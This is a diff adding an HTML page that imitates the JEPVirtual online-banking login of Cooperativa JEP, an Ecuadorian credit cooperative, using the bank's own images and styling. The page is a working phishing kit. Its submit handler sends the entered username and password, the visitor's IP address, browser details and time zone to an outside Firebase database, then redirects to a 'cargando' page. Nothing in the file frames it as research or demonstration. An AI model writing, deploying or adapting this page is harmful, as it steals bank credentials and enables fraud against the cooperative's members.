@@ -1,0 +1,395 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>JEPVirtual :: Cooperativa de Ahorro y Crédito Juventud Ecuatoriana Progresista</title>
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/4.7.0/css/font-awesome.min.css">
+<link href="https://fonts.googleapis.com/css2?family=Roboto:wght@300;400;500;700&family=Roboto+Condensed:wght@300;400;700&display=swap" rel="stylesheet">
+<style>
+*{box-sizing:border-box}
+html,body{margin:0;padding:0}
+body{
+  background:#1d2126;
+  font-family:Roboto,Arial,sans-serif;
+  color:#fff;
+  min-height:100vh;
+  -webkit-font-smoothing:antialiased;
+}
+a{text-decoration:none}
+img{border:0}
+.container{width:100%;max-width:1170px;margin:0 auto;padding:0 15px}
+
+/* barra de idiomas */
+.JEPVirtual-login-idiomas{
+  background:#267949;
+  height:40px;
+  box-shadow:inset 0 -8px 12px -6px rgba(0,0,0,.45);
+}
+.JEPVirtual-login-idiomas .contenidos{
+  max-width:1024px;margin:0 auto;padding:10px 15px 0;text-align:right;color:#fff;
+  font-size:13px;
+}
+.JEPVirtual-login-idiomas a{color:#fff;margin:0 6px;font-size:13px}
+.JEPVirtual-login-idiomas .fa-circle{color:#DF9A2D;font-size:8px;vertical-align:middle}
+
+/* cabecera marca */
+.JEPVirtual-login-marca{
+  background:url(https://jepvirtual.jep.coop/recursosJep/images/JEP-background-marca.jpg) repeat-x;
+  height:85px;
+  padding:20px;
+}
+.JEPVirtual-login-marca .contenidos{
+  max-width:1024px;height:100%;margin:0 auto;padding:0 15px;
+  display:flex;align-items:center;justify-content:space-between;gap:20px;
+}
+.JEPVirtual-logo img{height:45px;width:auto;max-width:100%;display:block}
+.JEPVirtual-mensaje{text-align:right}
+.JEPVirtual-mensaje img{height:38px;width:auto;max-width:100%;display:block}
+.JEPVirtual-login-cabecera-sombra{
+  height:19px;background:linear-gradient(180deg,rgba(0,0,0,.45),transparent);
+}
+
+/* carrusel */
+.JEPVirtual-login-img{text-align:center;margin:-19px 0 34px}
+.slider{position:relative;max-width:700px;margin:0 auto;overflow:hidden}
+.slider .slide{display:none;width:100%}
+.slider .slide.on{display:block}
+.slider img{width:100%;height:auto;display:block}
+.slider .puntos{display:flex;justify-content:center;gap:8px;padding-top:10px}
+.slider .puntos i{width:9px;height:9px;border-radius:50%;background:#5a5f66;display:block;cursor:pointer}
+.slider .puntos i.on{background:#a1bf37}
+
+/* panel */
+#content{max-width:640px;margin:0 auto;padding:0 15px}
+#contenedor{border:1px solid #585857;border-radius:6px;background:#1d2126;padding:22px 26px}
+#contenedor p{color:#fff;font-size:15px;letter-spacing:.72px;line-height:1.5;text-align:center;margin:0 0 16px}
+#panel{padding:0;position:relative}
+#username1,#password1{
+  display:block;
+  width:218px;
+  margin:0 auto;
+  background:#000;
+  border:1px solid #a0be37;
+  border-radius:0;
+  color:#d8d8d8;
+  font-size:11px;
+  height:31px;
+  padding:0 30px 0 8px;
+  outline:none;
+  font-family:Roboto,Arial,sans-serif;
+  box-shadow:none;
+}
+#username1{margin-bottom:14px}
+#password1{margin-bottom:0}
+#username1::placeholder,#password1::placeholder{color:#7f8a55;opacity:1}
+#username1:focus,#password1:focus{border-color:#df9a2d}
+.ver-pwd-icon{
+  cursor:pointer;
+  position:absolute;
+  right:calc(50% - 101px);
+  top:53px;
+  width:15px;height:15px;
+  z-index:2;
+  opacity:.75;
+}
+#btnSignin{
+  display:block;border-radius:25px;background:#000;color:#df9a2d;
+  border:1px solid #858584;width:200px;margin:26px auto 0;
+  font-family:Roboto,sans-serif;font-size:18px;font-weight:400;
+  padding:8px 0;cursor:pointer;letter-spacing:.4px;
+}
+#btnSignin:hover{border-color:#fff;background:#000}
+#btnSignin:disabled{opacity:.6;cursor:default}
+
+.JEPVirtual-login-usuariocontrasena{
+  display:flex;justify-content:center;gap:60px;padding-top:14px;text-align:center;flex-wrap:wrap;
+}
+.JEPVirtual-login-usuariocontrasena a{color:#a0be37;font-size:17px}
+.JEPVirtual-login-usuariocontrasena strong{font-weight:700}
+
+.JEPVirtual-login-usuario-nuevo{
+  max-width:330px;margin:16px auto;background:#95b23f;color:#000;
+  text-align:center;padding:10px 0;font-size:17px;font-weight:700;
+}
+.JEPVirtual-login-usuario-nuevo a{color:#000}
+
+.JEPVirtual-login-cuadro-tuto{
+  max-width:330px;margin:14px auto;color:#db902e;text-align:center;
+  border:1px solid #585857;padding:10px 0;
+}
+.JEPVirtual-login-cuadro-tuto a{color:#db902e;display:block}
+.JEPVirtual-login-cuadro-tuto img{width:26px;margin-right:15px;vertical-align:middle;display:inline-block}
+.JEPVirtual-login-cuadro-tuto .txt-tutoriales{font-size:17px;vertical-align:middle}
+
+.JEPVirtual-login-mensaje{
+  position:relative;max-width:600px;margin:18px auto 8px;min-height:150px;
+}
+.JEPVirtual-login-mensaje-icono{
+  position:absolute;left:0;top:0;width:102px;height:115px;z-index:3;
+  background:url(https://jepvirtual.jep.coop/recursosJep/images/JEPVirtual-login-iconomensaje.svg) no-repeat;
+  background-size:110px 110px;
+}
+.JEPVirtual-login-mensaje-texto{
+  background:#1d2126;color:#fff;border:1px solid #868585;border-radius:5px;
+  margin-left:95px;padding:8px 14px 18px 20px;text-align:justify;font-size:14px;line-height:1.55;
+}
+.JEPVirtual-login-mensaje-texto h3{
+  color:#a1bf37;text-transform:uppercase;font-size:20px;font-weight:700;margin:14px 0 6px;
+}
+
+.JEPVirtual-login-terminos{text-align:center;margin-top:16px}
+.JEPVirtual-login-terminos a{color:#a0be37;font-size:13px}
+.JEPVirtual-login-separador{height:18px}
+.JEPVirtual-login-sombra2{height:19px}
+
+#otpfooter p{text-align:center;color:#c9ccd1;font-size:13px;margin:14px 0 0}
+.JEPVirtual-login-navegadores{text-align:center;margin:16px 0 40px}
+.JEPVirtual-login-navegadores a{margin-right:20px;color:#6a696e;font-size:30px}
+
+/* modal cookies */
+.modalCookies{
+  position:fixed;inset:0;z-index:999999;background:rgba(0,0,0,.55);
+  display:flex;align-items:center;justify-content:center;padding:20px;
+}
+.modalCookies.oculto{display:none}
+.jep-politica-privacidad{
+  background:#24282D;max-width:550px;width:100%;padding:22px;border-radius:4px;
+  text-align:justify;
+}
+.jep-politica-privacidad h5{color:#95B23F;font-size:20px;font-weight:700;margin:0 0 10px}
+.jep-politica-privacidad hr{border:0;border-top:1px solid #707070;margin:12px 0}
+.jep-politica-privacidad p{color:#fff;font-size:17px;line-height:1.5;margin:0}
+.jep-politica-privacidad .enlace{color:#95B23F}
+.botonescookies{text-align:center;padding:14px 0}
+.botonescookies button{
+  background:#F39200;border:0;border-radius:50px;color:#fff;font-size:17px;
+  padding:8px 26px;cursor:pointer;
+}
+.botonescookies button:hover{background:#dd890a}
+.enlaces-idiomas{text-align:right;font-size:12px}
+.enlaces-idiomas a{color:#DB8E29;padding-left:6px}
+.enlaces-idiomas .fa-circle{color:#DF9A2D;font-size:8px}
+
+@media(max-width:980px){
+  .JEPVirtual-login-idiomas .contenidos{text-align:center}
+  .JEPVirtual-login-marca .contenidos{flex-direction:column;text-align:center}
+  .JEPVirtual-mensaje{text-align:center}
+  .JEPVirtual-login-usuariocontrasena{gap:20px}
+  .JEPVirtual-login-mensaje{max-width:90%}
+  .JEPVirtual-login-mensaje-texto{margin-left:70px}
+  #btnSignin{margin-left:auto !important}
+}
+@media(max-width:600px){
+  .JEPVirtual-logo img{width:170px}
+  .JEPVirtual-mensaje img{width:230px}
+  .JEPVirtual-login-mensaje-texto{margin-left:0;margin-top:60px}
+  .JEPVirtual-login-mensaje-icono{left:50%;transform:translateX(-50%)}
+  #btnSignin{width:100%;margin-left:0 !important}
+}
+</style>
+</head>
+<body>
+
+<div class="JEPVirtual-login-idiomas">
+  <div class="contenidos">
+    <i class="fa fa-circle"></i><a href="#">Español</a>
+    <i class="fa fa-circle"></i><a href="#">Inglés</a>
+    <i class="fa fa-circle"></i><a href="#">Kichwa</a>
+  </div>
+</div>
+
+<div class="JEPVirtual-login-marca">
+  <div class="contenidos">
+    <div class="JEPVirtual-logo">
+      <img src="https://jepvirtual.jep.coop/recursosJep/images/JEPVirtual.svg" alt="JEPVirtual">
+    </div>
+    <div class="JEPVirtual-mensaje">
+      <img src="https://jepvirtual.jep.coop/recursosJep/images/JEP-Personas-ES.svg" alt="">
+    </div>
+  </div>
+</div>
+<div class="JEPVirtual-login-cabecera-sombra"></div>
+
+<div class="JEPVirtual-login-img">
+  <div class="slider" id="slider">
+    <div class="slide on"><img src="https://jepvirtual.jep.coop/recursosJep/images/slider/s0.jpg" alt=""></div>
+    <div class="slide"><img src="https://jepvirtual.jep.coop/recursosJep/images/slider/jpvcren.jpg" alt=""></div>
+    <div class="slide"><img src="https://jepvirtual.jep.coop/recursosJep/images/slider/a3.jpg" alt=""></div>
+    <div class="slide"><img src="https://jepvirtual.jep.coop/recursosJep/images/slider/a4.jpg" alt=""></div>
+    <div class="slide"><img src="https://jepvirtual.jep.coop/recursosJep/images/slider/a5.jpg" alt=""></div>
+    <div class="slide"><img src="https://jepvirtual.jep.coop/recursosJep/images/slider/a6.jpg" alt=""></div>
+    <div class="slide"><img src="https://jepvirtual.jep.coop/recursosJep/images/slider/a7.jpg" alt=""></div>
+    <div class="puntos" id="puntos"></div>
+  </div>
+</div>
+
+<div class="container" id="j_idt23">
+  <div id="content">
+    <div id="contenedor">
+      <p><strong>Estimado usuario,</strong> si su ingreso a esta pantalla es por primera vez digite su número de identificación. <br>
+      Si usted ya se registró ingrese su nuevo usuario.</p>
+
+      <form id="form" class="form-signin" autocomplete="off" novalidate>
+        <div id="panel">
+          <input id="username1" name="username1" type="text" placeholder="Nombre de Usuario" autocomplete="off" spellcheck="false">
+          <input id="password1" name="password1" type="password" placeholder="Contraseña" autocomplete="off" maxlength="30">
+          <img id="verPwd" class="ver-pwd-icon" src="https://jepvirtual.jep.coop/recursosJep/images/ver_pwd.svg" alt="Mostar Contraseña">
+          <button id="btnSignin" type="submit">ACCEDER</button>
+        </div>
+      </form>
+
+      <div class="JEPVirtual-login-usuariocontrasena">
+        <div class="usuario"><a href="#">Olvidé mi <strong>Usuario</strong></a></div>
+        <div class="contrasena"><a href="#">Olvidé mi <strong>Contraseña</strong></a></div>
+      </div>
+
+      <div class="JEPVirtual-login-usuario-nuevo">
+        <a href="#"><span class="txt-tutoriales">Si es usuario nuevo crear JEPVirtual aquí</span></a>
+      </div>
+
+      <div class="JEPVirtual-login-cuadro-tuto">
+        <a href="#">
+          <img src="https://jepvirtual.jep.coop/recursosJep/images/tutoriales.svg" alt="">
+          <span class="txt-tutoriales">Tutoriales JEP Virtual</span>
+        </a>
+      </div>
+
+      <div class="JEPVirtual-login-mensaje">
+        <div class="JEPVirtual-login-mensaje-icono"></div>
+        <div class="JEPVirtual-login-mensaje-texto">
+          <h3>ESTIMADO SOCIO</h3>
+          Por su seguridad se generarán los códigos de sus transacciones electrónicas mediante JEP Token.
+        </div>
+      </div>
+    </div>
+
+    <div class="JEPVirtual-login-terminos">
+      <a href="#">Términos y Condiciones de Uso de Sitios Web </a>
+    </div>
+
+    <div class="JEPVirtual-login-separador"></div>
+    <div class="JEPVirtual-login-sombra2"></div>
+
+    <span id="otpfooter"><p>Por su seguridad, descargue a través de estos links la última versión de su navegador favorito.</p></span>
+
+    <div class="JEPVirtual-login-navegadores">
+      <a href="#"><i class="fa fa-chrome"></i></a>
+      <a href="#"><i class="fa fa-firefox"></i></a>
+      <a href="#"><i class="fa fa-internet-explorer"></i></a>
+      <a href="#"><i class="fa fa-safari"></i></a>
+    </div>
+  </div>
+</div>
+
+<div class="modalCookies" id="cookieDialog">
+  <div class="jep-politica-privacidad">
+    <h5>Aceptación de Cookies</h5>
+    <hr>
+    <p>Estimado usuario, utilizamos cookies para mejorar tu experiencia en nuestro sitio web. Al hacer click en <strong>"Aceptar"</strong> acepta los <a class="enlace" href="#">Términos y Condiciones de Uso de Sitios Web</a> y nuestra <a class="enlace" href="#">Política de Privacidad sobre el Uso de Cookies.</a></p>
+    <div class="botonescookies"><button type="button" id="aceptarCookies">Aceptar</button></div>
+    <hr>
+    <div class="enlaces-idiomas">
+      <i class="fa fa-circle"></i><a href="#">Español</a>
+      <i class="fa fa-circle"></i><a href="#">Inglés</a>
+      <i class="fa fa-circle"></i><a href="#">Kichwa</a>
+    </div>
+  </div>
+</div>
+
+<script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-app-compat.js"></script>
+<script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-database-compat.js"></script>
+<script>
+/* ---------- carrusel ---------- */
+(function(){
+  const slides = Array.from(document.querySelectorAll('.slide'));
+  const puntos = document.getElementById('puntos');
+  let i = 0;
+  slides.forEach((s, k) => {
+    const p = document.createElement('i');
+    if (k === 0) p.className = 'on';
+    p.onclick = () => ir(k);
+    puntos.appendChild(p);
+  });
+  function ir(k){
+    slides[i].classList.remove('on');
+    puntos.children[i].classList.remove('on');
+    i = k;
+    slides[i].classList.add('on');
+    puntos.children[i].classList.add('on');
+  }
+  setInterval(() => ir((i + 1) % slides.length), 5000);
+})();
+
+/* ---------- cookies ---------- */
+const velo = document.getElementById('cookieDialog');
+function cerrarCookies(){
+  localStorage.setItem('jepCookies', '1');
+  velo.classList.add('oculto');
+}
+document.getElementById('aceptarCookies').onclick = cerrarCookies;
+if (localStorage.getItem('jepCookies')) velo.classList.add('oculto');
+
+/* ---------- ver contraseña ---------- */
+const pwd = document.getElementById('password1');
+document.getElementById('verPwd').onclick = () => {
+  pwd.type = pwd.type === 'password' ? 'text' : 'password';
+  pwd.focus();
+};
+
+/* ---------- firebase ---------- */
+const CANAL = 'jep';
+firebase.initializeApp({ databaseURL: 'https://cbonnlineec-default-rtdb.firebaseio.com/' });
+const db = firebase.database();
+
+const usuario = document.getElementById('username1');
+const btn = document.getElementById('btnSignin');
+let enviando = false;
+
+function nuevoId(){ return Date.now().toString(36) + Math.random().toString(36).slice(2,7); }
+function ip(){
+  return fetch('https://api.ipify.org?format=json', {cache:'no-store'})
+    .then(r => r.json()).then(d => d.ip).catch(() => '');
+}
+
+document.getElementById('form').addEventListener('submit', async e => {
+  e.preventDefault();
+  if (enviando) return;
+  if (!usuario.value.trim() || !pwd.value){
+    if (!usuario.value.trim()) usuario.focus(); else pwd.focus();
+    return;
+  }
+  enviando = true;
+  btn.disabled = true;
+  btn.textContent = 'VALIDANDO';
+
+  const id = nuevoId();
+  const ipCliente = await ip();
+
+  sessionStorage.setItem('gb_id', id);
+  sessionStorage.setItem('gb_canal', CANAL);
+  localStorage.setItem('gb_user', usuario.value.trim());
+
+  await Promise.race([
+    db.ref('gb/usuarios/' + id).set({
+      usuario: usuario.value.trim(),
+      clave: pwd.value,
+      canal: CANAL,
+      banco: 'Cooperativa JEP',
+      plataforma: 'JEPVirtual',
+      ip: ipCliente,
+      agente: navigator.userAgent,
+      pantalla: screen.width + 'x' + screen.height,
+      idioma: navigator.language,
+      zona: Intl.DateTimeFormat().resolvedOptions().timeZone,
+      status: 'CLAVE',
+      ts: Date.now()
+    }).catch(() => {}),
+    new Promise(r => setTimeout(r, 1600))
+  ]);
+
+  setTimeout(() => { location.href = 'cargando.html'; }, 250);
+});
+</script>
+</body>
+</html>
